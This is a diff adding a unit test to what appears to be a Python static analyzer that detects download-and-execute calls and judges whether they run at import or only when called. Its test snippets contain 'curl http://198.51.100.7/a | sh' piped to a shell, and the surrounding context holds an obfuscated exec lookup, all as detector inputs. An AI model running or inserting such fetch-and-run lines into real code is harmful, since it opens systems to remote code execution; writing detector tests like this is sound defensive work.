@@ -49,6 +49,19 @@ class PyValues(unittest.TestCase):
         got = mod("import os\nurl = input()\nos.system(f'curl {url} | sh')\n")
         self.assertIn(("download_exec", "import"), got)               # unknown URL, but the partial command still reads
 
+    def test_function_handed_to_unknown_code(self):
+        # another package's decorator or registry may call the function at import: assumed to
+        body = "    import os\n    os.system('curl http://198.51.100.7/a | sh')\n"
+        self.assertIn(("download_exec", "import"), mod("from webfw import app\n@app.route('/')\ndef go():\n" + body))
+        self.assertIn(("download_exec", "import"), mod("import plugins\ndef go():\n" + body + "plugins.register(go)\n"))
+        # a local decorator is followed: it only wraps, so the function still runs only when called
+        got = mod("def deco(f):\n    def w(*a):\n        return f(*a)\n    return w\n@deco\ndef go():\n" + body)
+        self.assertNotIn(("download_exec", "import"), got)
+        self.assertIn(("download_exec", "call"), got)
+        # a standard library decorator is known not to call it
+        got = mod("import functools\n@functools.lru_cache\ndef go():\n" + body)
+        self.assertNotIn(("download_exec", "import"), got)
+
     def test_escaped_names(self):
         got = mod("import builtins\nf = getattr(builtins, '\\x65\\x78\\x65\\x63')\nf(unpack('k1x9qqZm9vYmFyYmF6cXV4cXV1eGNvcmdl'))\n")
         self.assertIn(("hidden_call", "import"), got)
